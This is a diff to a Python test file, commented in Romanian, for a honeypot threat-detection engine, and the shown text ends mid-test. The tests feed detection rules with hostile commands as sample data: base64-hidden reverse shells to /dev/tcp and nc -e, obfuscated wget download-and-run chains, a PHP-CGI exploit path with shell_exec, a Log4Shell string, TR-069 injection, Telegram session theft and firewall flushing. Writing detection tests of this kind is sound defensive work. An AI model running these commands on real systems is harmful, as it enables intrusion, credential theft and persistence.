@@ -1,6 +1,7 @@
 # Ruleaza din folderul threat-engine:  python test_filters.py
 # Fiecare test verifica o regula. Daca ceva s-a stricat, vezi exact care.
 
+import base64
 import json
 import os
 import random
@@ -12,21 +13,31 @@ from datetime import datetime, timedelta, timezone
 
 from filters import (check_event, command_words, is_internal, build_alert, alert_view, describe,
                      BruteForceTracker, HONEYTOKENS, COMMAND_PATTERNS, COMMAND_WORDS, HTTP_RULES,
-                     HEADER_RULES)
+                     HEADER_RULES, COMMAND_NAMES, command_names, reveal, unobfuscate, SPRAY_IPS)
 from events import validate_event
 from engine import Engine
 from storage import SqliteStorage, SCHEMA_VERSION
 import rebuild_db
 from reader import read_events
-from scoring import score_to_severity
-from sessions import group_sessions, session_summary, STAGES
+from scoring import score_to_severity, session_score, worst_session
+from sessions import group_sessions, session_summary, add_events, STAGES
 from recommendations import DEFAULT_RECOMMENDATION
 from profiles import attacker_profile
 from correlation import correlate, jaccard, gather_indicators, UnionFind
-from clustering import cluster, behavior_signature
+from clustering import cluster, behavior_signature, MIN_IPS
 from blocklist import format_blocklist
+from filters import check_persistence, expand_variables, MAX_GROWTH
+from sessions import COUNT_LIMIT, is_download
 from attack_techniques import technique_for, navigator_layer
-from texts import RULE_LABELS, present_stages, present_campaign, present_family
+from texts import (RULE_LABELS, REASON_TEMPLATES, TAG_LABELS, CAMPAIGN_REASONS, FAMILY_LABELS, present_stages,
+                   present_campaign, present_family, present_incident)
+from recommendations import recommend
+from fingerprint import normalize, script_hash
+from classification import classify, known_scanner
+from incidents import incidents
+from reports import file_kind, compare_nodes, downloads_by_kind
+from metrics import metrics_text
+from tags import event_tags, password_tags
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 
@@ -292,17 +303,32 @@ def test_attack_technique_tagging():
 
 
 def test_clustering_groups_similar_behavior():
-    # 2 boti IoT care se poarta la fel (telnet + busybox + descarcare) -> o familie
+    # 3 boti IoT care se poarta la fel (telnet + busybox + descarcare) -> o familie (DBSCAN: minim 3 IP-uri)
     def iot(ip):
         return {"source_ip": ip, "protocol": "TELNET",
                 "commands": ["/bin/busybox ECCHI", "wget http://x/m.arm7"],
                 "stages": ["connect", "login_success", "commands", "download"]}
     scanner = {"source_ip": "7.7.7.7", "protocol": "HTTP", "commands": [], "stages": ["connect"]}
-    families = cluster([iot("1.1.1.1"), iot("2.2.2.2"), scanner])
+    bots = [iot(f"{n}.{n}.{n}.{n}") for n in range(1, MIN_IPS + 1)]
+    families = cluster(bots + [scanner])
     assert len(families) == 1
-    assert families[0]["ips"] == ["1.1.1.1", "2.2.2.2"]
+    assert families[0]["ips"] == sorted(bot["source_ip"] for bot in bots)
     assert families[0]["code"] == "iot_botnet"
     assert present_family(families[0])["label"] == "botnet IoT (tip Mirai)"
+    # prea putine IP-uri, fara alti vecini: zgomot, nu familie
+    assert cluster(bots[:MIN_IPS - 1] + [scanner]) == []
+
+    # Lantul: 3 boti identici X, F seamana cu X si cu E, E seamana cu F si cu G, G doar cu E.
+    # Pragul vechi le lipea pe toate; acum E e margine (intra langa F, dar nu mai trage dupa el G).
+    def signs(ip, *commands):
+        return {"source_ip": ip, "protocol": "SSH", "stages": [], "commands": list(commands)}
+    x = [signs(f"10.0.0.{n}", "wget", "curl", "tftp") for n in range(3)]   # proto:SSH + 3 comenzi
+    f = signs("10.0.1.1", "wget", "curl", "chmod")                          # 3/5 cu X
+    e = signs("10.0.1.2", "wget", "chmod", "uname")                         # 3/5 cu F, 2/6 cu X
+    g = signs("10.0.1.3", "chmod", "uname", "whoami")                       # 3/5 cu E, 2/6 cu F
+    families = cluster(x + [f, e, g])
+    assert [fam["ips"] for fam in families] == [["10.0.0.0", "10.0.0.1", "10.0.0.2", "10.0.1.1", "10.0.1.2"]]
+    check_dbscan(x + [f, e, g])
 
 
 def http_login(path, user, password, ip="1.2.3.4", second=0):
@@ -407,7 +433,7 @@ def test_blocklist_uses_all_alerts():
     root = {"username": "root", "password": "root", "success": True}
     engine.ingest([full(ip=bad, when=now, credentials=root),                                   # 45
                    full(event_type="command_exec", ip=bad, when=now,
-                        payload_details={"command": "crontab -l"}),                           # 45
+                        payload_details={"command": "crontab /tmp/c"}),                           # 45
                    full(ip=lab, when=now, credentials=root),                                   # 45, privat
                    full(event_type="command_exec", ip="2.2.2.2", when=now,
                         payload_details={"command": "uname -a"})])                            # 6: prea putin
@@ -594,7 +620,7 @@ def test_ready_for_the_database():
     assert engine.summaries()[0]["stages"][0] == "connect"
     assert present_stages({"stages": ["connect", "persistence"]})["stages"] == ["conectare", "persistenta"]
     assert present_family({"code": "web_scanner", "common_behavior": []})["label"] == "scanner web"
-    for table in (COMMAND_PATTERNS, COMMAND_WORDS, HTTP_RULES, HEADER_RULES):
+    for table in (COMMAND_PATTERNS, COMMAND_WORDS, COMMAND_NAMES, HTTP_RULES, HEADER_RULES):
         assert all(rule in RULE_LABELS for _, _, rule in table)
     trick = command("uname; echo brute-force fisier-momeala")      # textul atacatorului nu schimba tehnica
     assert alert_view(build_alert(trick, check_event(trick)), trick)["technique"] == "T1082"
@@ -628,14 +654,35 @@ def test_ready_for_the_database():
         x, y = found[a], found[b]
         return bool((x["read"] & y["used"]) or (y["read"] & x["used"]) or (x["used"] & y["used"])
                     or (x["servers"] & y["servers"]) or (x["malware"] & y["malware"])
+                    or (x["scripts"] & y["scripts"])
                     or (len(x["passwords"]) >= 3 and len(y["passwords"]) >= 3
                         and jaccard(x["passwords"], y["passwords"]) >= 0.6))
 
+    assert any(found[ip]["scripts"] for ip in found)   # testul chiar acopera "acelasi script"
     assert sorted(c["ips"] for c in correlate(summaries)) == groups_from_pairs(list(found), linked)
-    signatures = behavior_signature(summaries)
-    assert sorted(f["ips"] for f in cluster(summaries)) == groups_from_pairs(
-        list(signatures), lambda a, b: jaccard(signatures[a], signatures[b]) >= 0.5)
+    check_dbscan(summaries)
     assert restarted.campaigns() is restarted.campaigns()   # si rezultatul sta in cache
+
+
+def check_dbscan(summaries):
+    """cluster() (pe semnaturi diferite, cu greutati) = DBSCAN facut de mana pe fiecare IP:
+    aceleasi nuclee in aceleasi familii; fiecare margine e langa un nucleu din familia ei;
+    zgomotul (fara nucleu in jur) nu e in nicio familie."""
+    signatures = behavior_signature(summaries)
+    ips = list(signatures)
+    near = {a: [b for b in ips if jaccard(signatures[a], signatures[b]) >= 0.5] for a in ips}   # el inclus
+    core = {ip for ip in ips if len(near[ip]) >= MIN_IPS}
+    expected = groups_from_pairs(sorted(core), lambda a, b: b in near[a])
+    expected += [[ip] for ip in sorted(core) if not any(ip in group for group in expected)]
+    families = cluster(summaries)
+    assert sorted(sorted(set(f["ips"]) & core) for f in families) == sorted(expected)
+    placed = {ip for f in families for ip in f["ips"]}
+    for family in families:
+        for ip in set(family["ips"]) - core:
+            assert any(other in core and other in family["ips"] for other in near[ip])
+    for ip in ips:
+        if ip not in core:
+            assert (ip in placed) == any(other in core for other in near[ip])
 
 
 # --- baza de date (SQLite) ------------------------------------------------
@@ -910,9 +957,793 @@ def test_rebuild_from_journal():
             storage.close()
 
 
+# --- reguli noi (SANS ISC / DShield, 07.12.2026) --------------------------------
+
+def rule_of(text):
+    return check_event(command(text)).rule
+
+
+def test_new_command_rules():
+    # recunoasterea dinaintea unui miner: procesoare, model, placa NVIDIA
+    for text in ("nproc", "cat /proc/cpuinfo | grep name | wc -l", "lscpu", "lspci | grep -i nvidia"):
+        assert rule_of(text) == "hardware_discovery", text
+    assert rule_of("uname -a; nproc") == "hardware_discovery"          # 8 > 6
+    # minerii concurenti
+    assert rule_of("ps | grep '[Mm]iner'") == "competitor_check"
+    assert check_event(command("ps | grep '[Mm]iner'")).details == {"match": "[mm]iner"}
+    assert rule_of("pkill -9 -f xmrig") == "competitor_check"
+    assert rule_of("/usr/bin/pkill kinsing") == "competitor_check"
+    assert score(command("ps aux")) == 0
+    assert score(command("echo miner")) == 0                            # numele singur nu ajunge
+    # sesiunea Telegram si modemurile GSM / SMS
+    assert rule_of("ls -la ~/.local/share/TelegramDesktop/tdata") == "credential_harvest"
+    assert rule_of("find / -name tdata") == "credential_harvest"
+    assert rule_of("curl http://169.254.169.254/computeMetadata/v1/") == "download_command"   # "metadata"
+    assert rule_of("ls /dev/ttyGSM*") == "sms_harvest"
+    assert rule_of("cat /etc/smsd.conf; ls /var/spool/sms/*") == "sms_harvest"
+    # schimbarea parolei: doar ca nume de comanda
+    for text in ('echo "root:Xk29aLq0" | chpasswd', 'echo -e "abc\\nabc" | passwd', "passwd root",
+                 "sudo passwd", "/usr/bin/passwd", "busybox passwd", "LANG=C passwd", "(echo a; echo a) | passwd"):
+        assert rule_of(text) == "password_change", text
+    assert rule_of("cat /etc/passwd") == "read_passwd"
+    assert rule_of("cat /etc/passwd | grep root") == "read_passwd"
+    assert command_names("echo root:x | /usr/sbin/chpasswd; cat /etc/passwd") == ["echo", "chpasswd", "cat"]
+    # atacul de 22 de secunde: chattr, hosts.deny
+    assert rule_of("chattr -ia .ssh; lsattr") == "attribute_change"
+    assert rule_of("chattr -ia .ssh; echo k >> .ssh/authorized_keys") == "ssh_key_persistence"   # 45 > 30
+    assert rule_of("echo > /etc/hosts.deny") == "firewall_tamper"
+    assert rule_of("iptables -F") == "firewall_tamper"
+    assert severity(command("echo > /etc/hosts.deny")) == "HIGH"
+    # vierme SSH
+    assert rule_of("sshpass -p 123456 ssh -o StrictHostKeyChecking=no root@203.0.113.9") == "lateral_movement"
+    # verifica daca e intr-un honeypot
+    assert rule_of("ls /home/cowrie") == "honeypot_check"
+
+
+def test_hidden_commands_are_revealed():
+    for text in ('w"g"et http://203.0.113.5/x', "w'g'et http://x/y", "w\\get http://x/y",
+                 "cd /tmp;${IFS}wget${IFS}http://x/y", "$'\\x77\\x67\\x65\\x74' http://x/y", "w$@get http://x/y",
+                 "cd${IFS%??}/tmp;wget${IFS}http://x/y"):
+        verdict = check_event(command(text))
+        assert verdict.rule == "download_command" and verdict.details.get("decoded"), text
+    assert unobfuscate("$'\\167\\147\\145\\164'") == "wget"                 # octal, ca printf
+    # o comanda normala nu ascunde nimic
+    assert reveal("cd /tmp; ls -la") == [] and reveal("uname -a") == []
+    assert score(command('echo "hello" > /tmp/x')) == 0
+    # sonda Mirai ramane sonda Mirai (si dupa decodare nu e nimic mai grav)
+    assert check_event(command("echo -e '\\x6b\\x61\\x6d\\x69'")).rule == "shell_probe"
+
+    # reverse shell ascuns in base64
+    payload = base64.b64encode(b"bash -i >& /dev/tcp/203.0.113.5/4444 0>&1").decode()
+    hidden = command(f"echo {payload} | base64 -d | bash")
+    assert check_event(hidden).rule == "reverse_shell" and severity(hidden) == "CRITICAL"
+    assert check_event(hidden).details["decoded"] is True
+    view = alert_view(build_alert(hidden, check_event(hidden)), hidden)
+    assert "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1" in view["decoded_command"]
+    # serverul de malware ascuns in base64: alerta de descarcare cu adresa lui, si in fisa sesiunii
+    payload = base64.b64encode(b"cd /tmp; wget http://198.51.100.7/bins/x.arm7; chmod +x x.arm7").decode()
+    hidden = command(f"echo {payload}|base64 --decode|sh")
+    assert check_event(hidden).details == {"url": "http://198.51.100.7/bins/x.arm7", "decoded": True}
+    assert reason(hidden) == "incercare de descarcare: http://198.51.100.7/bins/x.arm7"
+    events = [login("root", "root", True, 0), {**hidden, "session_id": "s1", "timestamp": "2026-11-17T10:00:01.000Z"}]
+    summary = session_summary("s1", events)
+    assert summary["downloads"] == ["http://198.51.100.7/bins/x.arm7"] and "download" in summary["stages"]
+    # base64 in base64
+    inner = base64.b64encode(b"nc -e /bin/sh 203.0.113.5 4444").decode()
+    outer = base64.b64encode(f"echo {inner} | base64 -d | sh".encode()).decode()
+    assert check_event(command(f"echo {outer} | base64 -d | sh")).rule == "reverse_shell"
+    # o cheie SSH sau binar in base64 nu se "decodeaza" in text
+    assert reveal("echo AAAAB3NzaC1yc2EAAAADAQABAAABAQC7 | base64 -d") == []
+
+
+def test_attacker_text_cannot_slow_us():
+    # textul vine de la atacator: niciun regex nu are voie sa devina patratic (100 KB -> minute)
+    nasty = ["grep " * 20000, "${IFS" * 20000, "a" * 100000 + " passwd", "x:" * 50000 + " passwd",
+             "echo " + "QUFB" * 25000 + " | base64 -d", '"' * 100000, "\\x" * 50000, "a" * 99999 + "1",
+             "a=" + "x" * 200 + ";" + "$a" * 50000, "a=b " * 25000, "a=" * 50000, "${a" * 30000]
+    began = datetime.now()
+    for text in nasty:
+        check_event(command(text))
+        normalize(text)
+        session_summary("s", [login("root", "root", True, 0), {**command(text), "session_id": "s"}])
+    assert (datetime.now() - began).total_seconds() < 5
+
+
+def test_php_cgi_exploit_and_tool_tags():
+    path = "/hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input"
+    redtail = http(path, ua="libredtail-http", body="<?php shell_exec('wget http://203.0.113.5/x'); ?>")
+    assert check_event(redtail).rule == "web_php_cgi" and severity(redtail) == "CRITICAL"
+    view = alert_view(build_alert(redtail, check_event(redtail)), redtail)
+    assert view["tags"] == ["redtail"] and view["technique"] == "T1190"
+    assert view["alert_reason"] == f"exploit PHP-CGI (CVE-2024-4577) (allow_url_include) pe ruta: {path}"
+    for agent, tag in (("Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)", "nmap"),
+                       ("Go-http-client/1.1", "go_http"), ("python-requests/2.31.0", "python_requests"),
+                       ("Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)", "censys")):
+        assert event_tags(http("/", ua=agent)) == [tag], agent
+    assert event_tags(http("/", ua="Mozilla/5.0 (Windows NT 10.0; Win64; x64)")) == []
+    assert event_tags(command("cd /tmp; ./redtail.arm7 ssh")) == ["redtail"]
+
+
+def test_honeypot_probe_logins():
+    tracker = BruteForceTracker()
+    probe = login("honeypot", "indexer", False, 0)
+    assert check_event(probe, tracker).rule == "honeypot_login"
+    assert reason(probe) == "login de test pentru honeypot (honeypot): honeypot:indexer"
+    assert check_event(login("admin", "definitely_not_valid_creds", False, 1), tracker).rule == "honeypot_login"
+    # acceptat de capcana: ramane login reusit (mai grav)
+    assert check_event(login("admin", "definitely_not_valid_creds", True, 2)).rule == "login_success"
+    assert len(tracker.failures["1.2.3.4"]) == 2                     # se numara si la brute force
+    assert technique_for("honeypot_login")[0] == "T1497.001"
+    assert score(login("admin", "admin123", False, 3), BruteForceTracker()) == 8   # login normal: ca inainte
+
+
+def test_known_bots_are_tagged():
+    events = [login("345gs5662d34", "345gs5662d34", False, 0), login("nproc", "nproc", False, 1)]
+    summary = session_summary("s1", events)
+    assert summary["tags"] == ["bot_345gs5662d34", "command_as_username"]
+    assert present_stages(summary)["tag_labels"][0] == "botnetul 345gs5662d34"
+    assert event_tags(login("root", "x", False, 0)) == []
+    assert event_tags(login("uname -a", "x", False, 0)) == ["command_as_username"]
+    # o eticheta, nu o alerta: fara brute force, un user obisnuit nu da alerta
+    assert score(login("345gs5662d34", "345gs5662d34", False, 0), BruteForceTracker()) == 0
+
+
+def test_tarpit_payload_is_checked():
+    def knock(payload=None):
+        return full(event_type="port_scan", protocol="TCP_RAW", target_port=7547, payload_details=payload)
+    assert check_event(knock()).rule == "port_probe"
+    tr069 = knock({"raw_data": "POST /UD/act?1 HTTP/1.1\\r\\n\\r\\n<NewNTPServer1>`cd /tmp;wget http://203.0.113.5/t`"
+                               "</NewNTPServer1>", "extracted_url": "http://203.0.113.5/t"})
+    assert check_event(tr069).rule == "download_attempt" and severity(tr069) == "HIGH"   # inainte: port_probe, 2p
+    assert check_event(knock({"raw_data": "GET /?x=${jndi:ldap://x/a} HTTP/1.1"})).rule == "web_log4shell"
+    assert check_event(knock({"raw_data": "\\x16\\x03\\x01\\x02\\x00\\x01"})).rule == "port_probe"   # TLS
+
+
+def test_distributed_brute_force():
+    start = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+
+    def attempt(ip, n, user="ubuntu", when=None):
+        return full(ip=ip, when=when or start + timedelta(seconds=n),
+                    credentials={"username": user, "password": f"p{n}", "success": False})
+
+    # IP-uri diferite, cate 2 parole fiecare, pe acelasi cont: alerta la al SPRAY_IPS-lea, o singura data
+    tracker = BruteForceTracker()
+    rules = []
+    for n in range(SPRAY_IPS + 5):
+        for k in range(2):
+            rules.append(check_event(attempt(f"203.0.113.{n}", 10 * n + k), tracker).rule)
+    assert rules.count("distributed_brute_force") == 1
+    assert rules.index("distributed_brute_force") == 2 * (SPRAY_IPS - 1)
+    assert "brute_force" not in rules
+    event = attempt("203.0.113.200", 1)
+    text = describe("distributed_brute_force", {"count": 20, "quiet": 2, "minutes": 10}, event)
+    assert text == "brute force distribuit pe contul ubuntu: 20 IP-uri, fiecare cu cel mult 2 parole gresite in 10 minute"
+
+    # un IP zgomotos (brute force clasic) nu se numara printre cele "linistite"
+    tracker = BruteForceTracker()
+    for n in range(30):
+        check_event(attempt("198.51.100.1", n), tracker)
+    rules = [check_event(attempt(f"203.0.113.{n}", 100 + n), tracker).rule for n in range(SPRAY_IPS - 1)]
+    assert "distributed_brute_force" not in rules
+    # dupa 10 minute, IP-urile vechi nu mai conteaza
+    later = start + timedelta(minutes=30)
+    assert check_event(attempt("203.0.113.250", 0, when=later), tracker).rule is None
+    assert check_event(attempt("203.0.113.251", 0, when=later), tracker).rule is None
+    # un cont de pe lista critica: prima incercare ramane "login pe cont critic" pana la prag
+    assert check_event(attempt("192.0.2.1", 0, user="root"), BruteForceTracker()).rule == "critical_user_login"
+
+    # lot care nu se poate salva: si numaratoarea pe cont revine la cum era
+    broken = Engine(BrokenStorage())
+    try:
+        broken.ingest([attempt(f"203.0.113.{n}", n) for n in range(3)])
+        assert False, "trebuia sa arunce OSError"
+    except OSError:
+        pass
+    assert broken.tracker.by_user == {} and broken.tracker.failures == {}
+    assert broken.counters["save_errors"] == 1 and broken.counters["batches"] == 0
+
+
+def test_session_speed_and_pace():
+    start = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+
+    def session(gaps, commands):
+        events = [full(ip="203.0.113.9", when=start,
+                       credentials={"username": "root", "password": "root", "success": True})]
+        when = start
+        for gap, text in zip(gaps, commands):
+            when += timedelta(seconds=gap)
+            events.append(full(event_type="command_exec", ip="203.0.113.9", when=when,
+                               payload_details={"command": text}))
+        return session_summary("s", events)
+
+    worm = session([1, 0.5, 0.5], ["uname -a", "echo k >> ~/.ssh/authorized_keys", 'echo "root:Xk29aLq0"|chpasswd'])
+    assert worm["seconds_to_persistence"] == 1.5 and "fast_persistence" in worm["tags"]
+    assert worm["command_count"] == 3 and worm["pace_seconds"] == 0.5 and "human_like" not in worm["tags"]
+    human = session([5, 12, 8, 20], ["ls", "cd /var/www", "ls -la", "cat config.php"])
+    assert human["pace_seconds"] == 13.3 and "human_like" in human["tags"]
+    assert human["seconds_to_persistence"] is None and "fast_persistence" not in human["tags"]
+    slow_worm = session([60, 60], ["uname -a", "crontab /tmp/c"])   # persistenta dupa 2 minute: nu e "rapida"
+    assert slow_worm["seconds_to_persistence"] == 120.0 and slow_worm["tags"] == []
+    # numaratoarea trece de limita listei (50 de comenzi pastrate)
+    many = session([0.1] * 80, ["id"] * 80)
+    assert many["command_count"] == 80 and len(many["commands"]) == 50
+
+    # fisa salvata de versiunea veche (fara campurile noi) primeste campurile la primul lot nou
+    old = session([1], ["uname -a"])
+    for key in ("command_count", "first_command_at", "last_command_at", "pace_seconds", "login_success_at",
+                "persistence_at", "seconds_to_persistence", "script_hash", "tags"):
+        del old[key]
+    add_events(old, [full(event_type="command_exec", ip="203.0.113.9", when=start + timedelta(seconds=3),
+                          payload_details={"command": "crontab /tmp/c"})])
+    assert old["command_count"] == 1 and "persistence" in old["stages"] and old["tags"] == []
+
+
+def test_script_fingerprint():
+    a = ["cd /tmp", "wget http://198.51.100.7/x.sh", 'echo "root:Xk29aLq0" | chpasswd', "sh x.sh"]
+    b = ["cd /tmp", "wget http://203.0.113.80/x.sh", 'echo "root:Pw8812zzq" | chpasswd', "sh x.sh"]
+    c = ["cd /tmp", 'w"g"et http://203.0.113.80/x.sh', "echo root:abc | chpasswd", "sh x.sh"]
+    assert script_hash(a) == script_hash(b) == script_hash(c)
+    assert normalize('echo "root:Xk29aLq0" | chpasswd') == "echo <cred> | chpasswd"
+    assert normalize("cd /tmp; wget http://1.2.3.4/x; ./x 5.6.7.8:23 345gs5662d34") == "cd /tmp; wget <url>; ./x <ip> <rnd>"
+    assert script_hash(a) != script_hash(["cd /tmp", "wget http://x/y.sh", "sh y.sh"])
+    assert script_hash(a[1:] + a[:1]) != script_hash(a)                 # alta ordine = alt script
+    assert script_hash(["uname -a", "nproc"]) is None                    # prea scurt
+
+    # corelare: 3 IP-uri cu acelasi script (servere si parole diferite) = o campanie
+    summaries = [{"source_ip": f"198.51.100.{n}", "commands": cmds} for n, cmds in enumerate([a, b, c])]
+    summaries.append({"source_ip": "192.0.2.1", "commands": ["cd /tmp", "wget http://x/y.sh", "sh y.sh"]})
+    campaigns = correlate(summaries)
+    assert [c["ips"] for c in campaigns] == [["198.51.100.0", "198.51.100.1", "198.51.100.2"]]
+    assert campaigns[0]["reason_codes"] == ["same_script"]
+    assert present_campaign(campaigns[0])["reasons"] == ["acelasi script (aceleasi comenzi, in aceeasi ordine)"]
+
+
+def test_same_subnet_link():
+    def seen(ip, minute, protocol="SSH", hour=10):
+        return {"source_ip": ip, "protocol": protocol, "start": f"2026-12-07T{hour:02d}:{minute:02d}:00.000Z"}
+    found = correlate([seen("203.0.113.5", 0), seen("203.0.113.77", 40), seen("203.0.113.90", 59, "HTTP"),
+                       seen("198.51.100.5", 1)])
+    assert [(c["ips"], c["reason_codes"]) for c in found] == [(["203.0.113.5", "203.0.113.77"], ["same_subnet"])]
+    assert correlate([seen("203.0.113.5", 0), seen("203.0.113.77", 1, hour=11)]) == []   # 61 de minute
+    # un sir de sesiuni la mai putin de o ora una de alta leaga si capetele
+    chain = correlate([seen("203.0.113.1", 0), seen("203.0.113.2", 50), seen("203.0.113.3", 40, hour=11)])
+    assert chain[0]["ips"] == ["203.0.113.1", "203.0.113.2", "203.0.113.3"]
+    assert correlate([seen("2001:db8:0:1::5", 0), seen("2001:db8:0:1::99", 5)])[0]["size"] == 2   # IPv6: /64
+    assert correlate([seen("2001:db8:0:1::5", 0), seen("2001:db8:0:2::5", 5)]) == []
+
+
+def test_incidents_group_alerts():
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    start = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+    ip = "203.0.113.50"
+    scans = [full(event_type="port_scan", ip=ip, when=start + timedelta(seconds=n), protocol="TCP_RAW",
+                  target_port=1000 + n) for n in range(30)]
+    later = full(event_type="port_scan", ip=ip, when=start + timedelta(minutes=40), protocol="TCP_RAW")
+    ssh = full(ip=ip, when=start + timedelta(seconds=5), credentials={"username": "root", "password": "root",
+                                                                       "success": True})
+    engine.ingest(scans + [later, ssh])
+    found = engine.incidents()
+    assert [(i["protocol"], i["alert_count"], i["severity"]) for i in found] == [
+        ("TCP_RAW", 1, "LOW"), ("SSH", 1, "CRITICAL"), ("TCP_RAW", 30, "LOW")]
+    assert found[2]["rules"] == ["port_probe"] and found[2]["techniques"] == ["T1046"]
+    assert present_incident(found[1])["rule_labels"] == ["login reusit"]
+    assert incidents([]) == []
+
+
+def test_known_scanners_are_benign():
+    assert known_scanner("167.94.138.120") == "censys"
+    assert known_scanner("2602:80d:1003::5") == "censys"
+    assert known_scanner("87.236.176.199") == "driftnet"
+    assert known_scanner("8.8.8.8") is None and known_scanner("nu-e-ip") is None
+    assert classify("167.94.138.120", 50) == ("benign", "censys")       # castiga si peste o alerta grava
+    assert classify("203.0.113.5", 45) == ("malicious", None)
+    assert classify("203.0.113.5", 2) == ("unknown", None)
+    assert classify("203.0.113.5", 2, ["censys"]) == ("benign", "censys")   # se prezinta, n-a facut nimic
+    assert classify("203.0.113.5", 45, ["censys"]) == ("malicious", None)   # User-Agent fals + atac
+
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    now = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+    censys, other = "167.94.138.120", "203.0.113.5"
+    engine.ingest([full(event_type="port_scan", ip=ip, when=now, protocol="TCP_RAW", target_port=port)
+                   for ip in (censys, other) for port in range(20)])
+    assert engine.blocklist() == [(other, 40)]                             # 20 x 2p, dar Censys nu
+    profile = engine.attacker(censys)
+    assert (profile["classification"], profile["actor"]) == ("benign", "censys")
+    assert present_stages(profile)["classification_label"] == "benign (scaner cunoscut)"
+    assert engine.attacker(other)["classification"] == "unknown"
+
+
+def test_attacker_returns_after_long_pause():
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    first = datetime(2026, 8, 1, 10, 0, tzinfo=timezone.utc)
+    ip = "203.0.113.60"
+    events = [full(ip=ip, when=first + timedelta(seconds=n), session_id="a",
+                   credentials={"username": "root", "password": pw, "success": False})
+              for n, pw in enumerate(("xc3511", "vizxv", "888888"))]
+    events.append(full(ip=ip, when=first + timedelta(days=95), session_id="b",
+                       credentials={"username": "root", "password": "admin", "success": False}))
+    engine.ingest(events)
+    profile = engine.attacker(ip)
+    assert "returned_after_pause" in profile["tags"] and profile["longest_pause_days"] == 95.0
+    assert "iot_default_passwords" in profile["tags"]
+    assert password_tags(["xc3511", "vizxv"]) == []                         # prea putine
+    assert password_tags(["Tr0ub4dor", "correct-horse", "xc3511"]) == []
+    engine.ingest([full(ip="198.51.100.3", when=first + timedelta(days=n), session_id=f"c{n}",
+                        credentials={"username": "root", "password": "x", "success": False}) for n in range(3)])
+    assert "returned_after_pause" not in engine.attacker("198.51.100.3")["tags"]   # o zi pauza
+
+
+def test_nodes_and_downloads():
+    summaries = [
+        {"source_ip": "1.1.1.1", "node_id": "gw-ro", "protocol": "TELNET", "start": "2026-12-06T10:00:00.000Z",
+         "downloads": ["http://198.51.100.7/bins/mirai.arm7", "http://198.51.100.7/bins/mirai.mips"],
+         "script_hash": "abc"},
+        {"source_ip": "1.1.1.1", "node_id": "gw-de", "protocol": "SSH", "start": "2026-12-07T10:00:00.000Z",
+         "downloads": ["http://203.0.113.9/x.sh"]},
+        {"source_ip": "2.2.2.2", "node_id": "gw-de", "protocol": "SSH", "start": "2026-12-07T11:00:00.000Z"},
+    ]
+    nodes = {node["node_id"]: node for node in compare_nodes(summaries)}
+    assert nodes["gw-de"]["only_here_ips"] == 1 and nodes["gw-de"]["only_here_ip_examples"] == ["2.2.2.2"]
+    assert nodes["gw-ro"]["only_here_ips"] == 0 and nodes["gw-ro"]["only_here_servers"] == ["198.51.100.7"]
+    assert nodes["gw-ro"]["only_here_scripts"] == ["abc"] and nodes["gw-de"]["sessions"] == 2
+    for url, kind in (("http://x/bins/mirai.arm7", "arm7"), ("http://x/sora.x86_64", "x86_64"), ("http://x/farm", "other"),
+                      ("http://x/search", "other"), ("1.2.3.4/bins/k.mpsl", "mpsl"), ("http://x/a.sh", "shell_script"),
+                      ("tftp://x/m-mips", "mips"), ("http://x/", "other"), ("http://[::1", "other")):
+        assert file_kind(url) == kind, url
+    assert downloads_by_kind(summaries) == {
+        "days": [{"day": "2026-12-06", "kinds": {"arm7": 1, "mips": 1}},
+                 {"day": "2026-12-07", "kinds": {"shell_script": 1}}],
+        "total": {"arm7": 1, "mips": 1, "shell_script": 1}}
+
+
+def test_metrics_for_prometheus():
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    now = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+    engine.ingest([failed_login("203.0.113.5", n, now + timedelta(seconds=n)) for n in range(3)] + ["stricat"])
+    text = metrics_text(engine.stats_dict(), engine.counters)
+    assert 'honeypot_events_total{type="login_attempt"} 3' in text
+    assert 'honeypot_alerts_total{severity="LOW"} 1' in text             # root, prima incercare
+    assert "honeypot_receiver_rejected_total 1" in text and "honeypot_receiver_batches_total 1" in text
+    line = re.compile(r'^[a-z_]+(\{[a-z_]+="(?:[^"\\]|\\.)*"(,[a-z_]+="(?:[^"\\]|\\.)*")*\})? \d+$')
+    for row in text.splitlines():
+        assert row.startswith("# ") or line.match(row), row
+    tricky = dict(engine.stats_dict(), alerts_by_protocol={'a"b\\c\nd': 1})
+    assert 'protocol="a\\"b\\\\c\\nd"} 1' in metrics_text(tricky, engine.counters)
+
+
+def test_every_new_rule_is_complete():
+    new_rules = ["hardware_discovery", "competitor_check", "credential_harvest", "sms_harvest", "password_change",
+                 "attribute_change", "firewall_tamper", "lateral_movement", "honeypot_check", "honeypot_login",
+                 "web_php_cgi", "distributed_brute_force", "cryptominer", "account_create", "boot_persistence",
+                 "service_persistence", "persistence_check"]
+    for rule in new_rules:
+        assert technique_for(rule) is not None, rule
+        assert recommend(rule) != DEFAULT_RECOMMENDATION, rule
+        assert rule in RULE_LABELS or rule in REASON_TEMPLATES, rule
+    import clustering
+    import tags
+    for _, tag in tags.USER_AGENT_TOOLS + tags.COMMAND_TOOLS + list(tags.KNOWN_BOT_USERS.items()):
+        assert tag in TAG_LABELS, tag
+    for tag in ("command_as_username", "fast_persistence", "human_like", "returned_after_pause",
+                "iot_default_passwords"):
+        assert tag in TAG_LABELS, tag
+    assert all(code in FAMILY_LABELS for _, code in clustering.FAMILY_RULES)
+    assert "same_script" in CAMPAIGN_REASONS and "same_subnet" in CAMPAIGN_REASONS
+
+
+def test_persistence_needs_a_write():
+    # doar citeste: recunoastere (6p), nu persistenta CRITICAL ca inainte
+    for text in ("crontab -l", "crontab -l 2>/dev/null", "cat /etc/crontab", "ls -la /etc/cron.d/",
